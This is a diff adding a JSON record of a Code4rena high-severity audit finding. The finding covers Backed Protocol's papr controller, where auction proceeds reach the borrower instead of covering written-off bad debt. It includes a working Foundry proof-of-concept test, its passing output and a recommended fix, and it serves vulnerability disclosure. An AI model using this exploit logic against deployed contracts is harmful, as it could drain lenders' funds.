@@ -1,0 +1,114 @@
+{
+  "assignment": {
+    "category": "liquidation",
+    "modes": [
+      "content"
+    ],
+    "rule_ids": [
+      "liquidation.bad_debt"
+    ],
+    "subcategory": "bad_debt"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\nThe proceeds from the collateral auctions will not be used to fill the debt shortfall, but be transferred directly to the borrower.\n\n### Proof of Concept\n\nAssume N is an allowed NFT, B is a borrower, the vault V is `_vaultInfo[B][N]`:\n\n1.  B add two NFTs (N-1 and N-2) as collaterals to vault V.\n2.  B [increaseDebt()](https://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L138) of vault V.\n3.  The vault V becomes liquidatable.\n4.  Someone calls [startLiquidationAuction()](https://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L297) to liquidate collateral N-1.\n5.  No one buys N-1 because the price of N is falling.\n6.  After [liquidationAuctionMinSpacing - 2days](https://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L41), someone calls [startLiquidationAuction()](https://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L297) to liquidate collateral N-2.\n7.  Someone calls [purchaseLiquidationAuctionNFT](https://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L264) to purchase N-1. Partial of the debt is filled, while the remaining (shortfall) is burnt:\n\n```solidity\nif (isLastCollateral && remaining != 0) {\n    /// there will be debt left with no NFTs, set it to 0\n    _reduceDebtWithoutBurn(auction.nftOwner, auction.auctionAssetContract, remaining);\n}\n```\n\n8.  Someone calls [purchaseLiquidationAuctionNFT](https://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L264) to purchase N-2. All the excess will be transferred to B because `neededToSaveVault` is 0 and `debtCached` is 0:\n\n```solidity\nif (excess > 0) {\n    remaining = _handleExcess(excess, neededToSaveVault, debtCached, auction);\n}\n```\n\n**The tokens being transferred to the borrower in step 8 should be used to fill the shortfall of the vault.**\nTest code for PoC:\n\n```solidity\ndiff --git a/test/paprController/PoC.sol b/test/paprController/PoC.sol\nnew file mode 100644\nindex 0000000..0b12914\n--- /dev/null\n+++ b/test/paprController/PoC.sol\n@@ -0,0 +1,147 @@\n+// SPDX-License-Identifier: GPL-2.0-or-later\n+pragma solidity ^0.8.17;\n+\n+import \"forge-std/console.sol\";\n+import {ERC721} from \"solmate/tokens/ERC721.sol\";\n+\n+import {ReservoirOracleUnderwriter} from \"../../src/ReservoirOracleUnderwriter.sol\";\n+import {INFTEDA} from \"../../src/NFTEDA/extensions/NFTEDAStarterIncentive.sol\";\n+\n+import {BasePaprControllerTest} from \"./BasePaprController.ft.sol\";\n+import {IPaprController} from \"../../src/interfaces/IPaprController.sol\";\n+\n+contract PoC is BasePaprControllerTest {\n+    event ReduceDebt(address indexed account, ERC721 indexed collateralAddress, uint256 amount);\n+    event Transfer(address indexed from, address indexed to, uint256 amount);\n+\n+    INFTEDA.Auction auction1;\n+    INFTEDA.Auction auction2;\n+    address purchaser = address(2);\n+\n+    function setUp() public override {\n+        super.setUp();\n+\n+        // mint a second collateral\n+        nft.mint(borrower, collateralId+1);\n+        // add collaterals, loan max and sells\n+        _addCollaterals();\n+        _loanMaxAndSell();\n+        // borrower now has 2.9... USD\n+        assertGt(underlying.balanceOf(borrower), 2.9e6);\n+\n+        // prepare purchaser\n+        vm.startPrank(purchaser);\n+        safeTransferReceivedArgs.debt = controller.maxDebt(oraclePrice) - 10;\n+        safeTransferReceivedArgs.proceedsTo = purchaser;\n+        safeTransferReceivedArgs.swapParams.minOut = 0;\n+        for (uint i = 0; i < 3; i ++) {\n+            nft.mint(purchaser, 10+i);\n+            nft.safeTransferFrom(purchaser, address(controller), 10+i, abi.encode(safeTransferReceivedArgs));\n+        }\n+        vm.stopPrank();\n+        // purchaser now has 4.4... papr\n+        assertGt(debtToken.balanceOf(purchaser), 4.4e18);\n+\n+        // make max loan liquidatable\n+        vm.warp(block.timestamp + 1 days);\n+        priceKind = ReservoirOracleUnderwriter.PriceKind.TWAP;\n+        oracleInfo = _getOracleInfoForCollateral(collateral.addr, underlying);\n+    }\n+\n+    function testPoC() public {\n+        vm.startPrank(purchaser);\n+        debtToken.approve(address(controller), type(uint256).max);\n+\n+        // start auction1, collateralId\n+        oracleInfo = _getOracleInfoForCollateral(collateral.addr, underlying);\n+        auction1 = controller.startLiquidationAuction(borrower, collateral, oracleInfo);\n+\n+        // nobody purchage auction1 for some reason(like nft price falling)\n+\n+        // start auction2, collateralId+1\n+        vm.warp(block.timestamp + controller.liquidationAuctionMinSpacing());\n+        oracleInfo = _getOracleInfoForCollateral(collateral.addr, underlying);\n+        auction2 = controller.startLiquidationAuction(\n+            borrower, IPaprController.Collateral({id: collateralId+1, addr: nft}),  oracleInfo);\n+\n+        IPaprController.VaultInfo memory info = controller.vaultInfo(borrower, collateral.addr);\n+        assertGt(info.debt, 2.99e18);\n+\n+        // purchase auction1\n+        uint256 beforeBalance = debtToken.balanceOf(borrower);\n+        uint256 price = controller.auctionCurrentPrice(auction1);\n+        uint256 penalty = price * controller.liquidationPenaltyBips() / 1e4;\n+        uint256 reduced = price - penalty;\n+        uint256 shortfall = info.debt - reduced;\n+        // burn penalty\n+        vm.expectEmit(true, true, false, true);\n+        emit Transfer(address(controller), address(0), penalty);\n+        // reduce debt (partial)\n+        vm.expectEmit(true, false, false, true);\n+        emit ReduceDebt(borrower, collateral.addr, reduced);\n+        vm.expectEmit(true, true, false, true);\n+        emit Transfer(address(controller), address(0), reduced);\n+        //!! burning the shortfall debt not covered by auction\n+        vm.expectEmit(true, false, false, true);\n+        emit ReduceDebt(borrower, collateral.addr, shortfall);\n+        oracleInfo = _getOracleInfoForCollateral(collateral.addr, underlying);\n+        controller.purchaseLiquidationAuctionNFT(auction1, price, purchaser, oracleInfo);\n+\n+        // reduced: 0.65..\n+        assertLt(reduced, 0.66e18);\n+        // fortfall: 2.34..\n+        assertGt(shortfall, 2.34e18);\n+        //!! debt is 0 now\n+        info = controller.vaultInfo(borrower, collateral.addr);\n+        assertEq(info.debt, 0);\n+\n+        // purchase auction2\n+        // https://www.wolframalpha.com/input?i=solve+3+%3D+8.999+*+0.3+%5E+%28x+%2F+86400%29\n+        vm.warp(block.timestamp + 78831);\n+        beforeBalance = debtToken.balanceOf(borrower);\n+        price = controller.auctionCurrentPrice(auction2);\n+        penalty = price * controller.liquidationPenaltyBips() / 1e4;\n+        uint256 payouts = price - penalty;\n+        // burn penalty\n+        vm.expectEmit(true, true, false, true);\n+        emit Transfer(address(controller), address(0), penalty);\n+        //!! reduce 0 because debt is 0\n+        vm.expectEmit(true, false, false, true);\n+        emit ReduceDebt(borrower, collateral.addr, 0);\n+        vm.expectEmit(true, true, false, true);\n+        emit Transfer(address(controller), address(0), 0);\n+        //!! borrower get the payouts that should be used to reduce the shortfall debt\n+        vm.expectEmit(true, true, false, true);\n+        emit Transfer(address(controller), borrower, payouts);\n+        oracleInfo = _getOracleInfoForCollateral(collateral.addr, underlying);\n+        controller.purchaseLiquidationAuctionNFT(auction2, price, purchaser, oracleInfo);\n+\n+        //!! borrower wins\n+        uint256 afterBalance = debtToken.balanceOf(borrower);\n+        assertEq(afterBalance - beforeBalance, payouts);\n+        assertGt(payouts, 2.4e18);\n+    }\n+\n+    function _addCollaterals() internal {\n+        vm.startPrank(borrower);\n+        nft.setApprovalForAll(address(controller), true);\n+        IPaprController.Collateral[] memory c = new IPaprController.Collateral[](2);\n+        c[0] = collateral;\n+        c[1] = IPaprController.Collateral({id: collateralId+1, addr: nft});\n+        controller.addCollateral(c);\n+        vm.stopPrank();\n+    }\n+\n+    function _loanMaxAndSell() internal {\n+        oracleInfo = _getOracleInfoForCollateral(collateral.addr, underlying);\n+        IPaprController.SwapParams memory swapParams = IPaprController.SwapParams({\n+            amount: controller.maxDebt(oraclePrice*2) - 4,\n+            minOut: 1,\n+            sqrtPriceLimitX96: _maxSqrtPriceLimit({sellingPAPR: true}),\n+            swapFeeTo: address(0),\n+            swapFeeBips: 0\n+        });\n+        vm.prank(borrower);\n+        controller.increaseDebtAndSell(borrower, collateral.addr, swapParams, oracleInfo);\n+    }\n+}\n```\n\nTest output:\n\n    Running 1 test for test/paprController/PoC.sol:PoC\n    [PASS] testPoC() (gas: 720941)\n    Test result: ok. 1 passed; 0 failed; finished in 1.21s\n\n### Tools Used\n\nVS Code\n\n### Recommended Mitigation Steps\n\nThe debt shortfall should be recorded and accumulated when the debt is burnt directly. Fill the shortfall first in later liquidation.\n\nImplementation code:\n\n```solidity\ndiff --git a/src/PaprController.sol b/src/PaprController.sol\nindex 284b3f4..d7e4cea 100644\n--- a/src/PaprController.sol\n+++ b/src/PaprController.sol\n@@ -61,6 +61,8 @@ contract PaprController is\n\n     /// @dev account => asset => vaultInfo\n     mapping(address => mapping(ERC721 => IPaprController.VaultInfo)) private _vaultInfo;\n+    /// @dev account => asset => shortfall amount\n+    mapping(address => mapping(ERC721 => uint256)) private _shortfall;\n\n     /// @dev does not validate args\n     /// e.g. does not check whether underlying or oracleSigner are address(0)\n@@ -288,6 +290,8 @@ contract PaprController is\n         }\n\n         if (isLastCollateral && remaining != 0) {\n+            // increase shortfall\n+            _shortfall[auction.nftOwner][auction.auctionAssetContract] += remaining;\n             /// there will be debt left with no NFTs, set it to 0\n             _reduceDebtWithoutBurn(auction.nftOwner, auction.auctionAssetContract, remaining);\n         }\n@@ -408,6 +412,10 @@ contract PaprController is\n         return _vaultInfo[account][asset];\n     }\n\n+    function shortfall(address account, ERC721 asset) external view returns (uint256) {\n+        return _shortfall[account][asset];\n+    }\n+\n     /// INTERNAL NON-VIEW ///\n\n     function _addCollateralToVault(address account, IPaprController.Collateral memory collateral) internal {\n@@ -543,7 +551,20 @@ contract PaprController is\n             // we owe them more papr than they have in debt\n             // so we pay down debt and send them the rest\n             _reduceDebt(auction.nftOwner, auction.auctionAssetContract, address(this), debtCached);\n-            papr.transfer(auction.nftOwner, totalOwed - debtCached);\n+\n+            uint256 payout = totalOwed - debtCached;\n+            uint256 burnShortfall = _shortfall[auction.nftOwner][auction.auctionAssetContract];\n+            if (burnShortfall >= payout) {\n+                burnShortfall = payout;\n+            }\n+            if (burnShortfall > 0) {\n+                // burn the previous shortfall\n+                PaprToken(address(papr)).burn(address(this), burnShortfall);\n+                _shortfall[auction.nftOwner][auction.auctionAssetContract] -= burnShortfall;\n+            }\n+            if (payout > burnShortfall) {\n+                papr.transfer(auction.nftOwner, payout - burnShortfall);\n+            }\n         } else {\n             // reduce vault debt\n             _reduceDebt(auction.nftOwner, auction.auctionAssetContract, address(this), totalOwed);\n```\n\n**[Jeiwan (warden) commented](https://github.com/code-423n4/2022-12-backed-findings/issues/97#issuecomment-1369802651):**\n > State mismanagement causes writing off of a bad debt while there's still a collateral NFT being auctioned. As a result, the proceedings of the auction are not used to repay the bad debt and are sent directly to the debtor.\n\n**[wilsoncusack (Backed) confirmed and commented](https://github.com/code-423n4/2022-12-backed-findings/issues/97#issuecomment-1370080925):**\n > Agree with @Jeiwan. The `isLastCollateral` check should also check whether there is another auction ongoing: https://github.com/with-backed/papr/blob/9528f2711ff0c1522076b9f93fba13f88d5bd5e6/src/PaprController.sol#L525-L527\n\n***\n\n",
+    "contest_id": "196",
+    "contest_link": "https://code4rena.com/contests/2022-12-papr-contest",
+    "contest_prize_txt": "$60,500 USDC",
+    "finders_count": 4,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 4,
+    "github_link": "https://github.com/code-423n4/2022-12-backed-findings/issues/97",
+    "id": "6202",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "HollaDieWaldfee"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "rvierdiiev"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "bin2chen"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hihen"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "Liquidation"
+        }
+      },
+      {
+        "tags_tag": {
+          "title": "Business Logic"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "253",
+    "protocol_name": "Backed Protocol",
+    "protocols_protocol": {
+      "name": "Backed Protocol",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Bridge"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Services"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Liquidity manager"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "h-01-borrowers-may-earn-auction-proceeds-without-filling-the-debt-shortfall-code4rena-backed-protocol-papr-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-12-backed",
+    "sponsor_link": "https://twitter.com/backed_xyz",
+    "sponsor_name": "Backed Protocol",
+    "summary": "\nThis bug report is about a vulnerability in the PaprController.sol smart contract, which allows proceeds from collateral auctions to be transferred directly to the borrower instead of being used to fill the debt shortfall. The vulnerability occurs when someone calls the startLiquidationAuction() and purchaseLiquidationAuctionNFT() functions, and no one buys the NFT because the price of N is falling. This results in the tokens being transferred to the borrower instead of being used to fill the shortfall of the vault.\n\nThe recommended mitigation step is to record and accumulate the debt shortfall when the debt is burnt directly, and fill the shortfall first in later liquidation.\n\nThe tools used to find the vulnerability were VS Code and the test code used for the proof of concept is provided in the report.",
+    "title": "[H-01] Borrowers may earn auction proceeds without filling the debt shortfall"
+  }
+}
